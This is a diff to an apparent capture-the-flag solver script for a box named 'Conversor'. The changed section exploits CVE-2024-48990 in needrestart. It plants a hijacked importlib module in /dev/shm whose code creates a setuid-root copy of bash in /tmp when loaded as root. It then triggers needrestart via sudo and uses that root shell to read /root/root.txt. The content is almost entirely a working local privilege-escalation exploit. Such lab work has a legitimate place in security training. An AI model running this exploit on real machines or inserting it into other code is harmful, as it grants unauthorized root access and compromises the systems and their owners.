@@ -188,25 +188,27 @@ def main() -> None:
 
     # CVE-2024-48990: needrestart imports PYTHONPATH-controlled importlib
     # from a running Python process while scanning it as root.
-    setup = """mkdir -p /dev/shm/ttpnr/importlib
-cat > /dev/shm/ttpnr/importlib/__init__.py <<'PY'
+    setup = """mkdir -p /dev/shm/importlib
+cat > /dev/shm/importlib/__init__.py <<'PY'
 import os
 if os.geteuid() == 0:
     os.system('cp /bin/bash /tmp/conversor-rootbash && chmod 4755 /tmp/conversor-rootbash')
 PY
-cat > /dev/shm/ttpnr/hold.py <<'PY'
+cat > /dev/shm/hold.py <<'PY'
 import time
 while True:
     time.sleep(1)
 PY
-nohup env PYTHONPATH=/dev/shm/ttpnr python3 /dev/shm/ttpnr/hold.py >/dev/shm/ttpnr/hold.log 2>&1 </dev/null &
+nohup env PYTHONPATH=/dev/shm python3 /dev/shm/hold.py >/dev/shm/hold.log 2>&1 </dev/null &
 sleep 1
-pgrep -af '/dev/shm/ttpnr/hold.py' >/dev/null
+ps -eo args | awk '$1 ~ /python3$/ && $2 == "/dev/shm/hold.py" {found=1} END {exit !found}'
 """
     started = ssh(setup)
     assert started.returncode == 0, (started.stdout, started.stderr)
     time.sleep(3)
-    escalate = ssh("sudo -n /usr/sbin/needrestart", timeout=90)
+    escalate = ssh("sudo -n /usr/sbin/needrestart -v", timeout=90)
+    print("NEEDRESTART STDOUT:", escalate.stdout, flush=True)
+    print("NEEDRESTART STDERR:", escalate.stderr, flush=True)
     assert escalate.returncode == 0, (escalate.stdout, escalate.stderr)
     proof = ssh("/tmp/conversor-rootbash -p -c 'id -u; cat /root/root.txt'", timeout=30)
     assert proof.returncode == 0, (proof.stdout, proof.stderr)
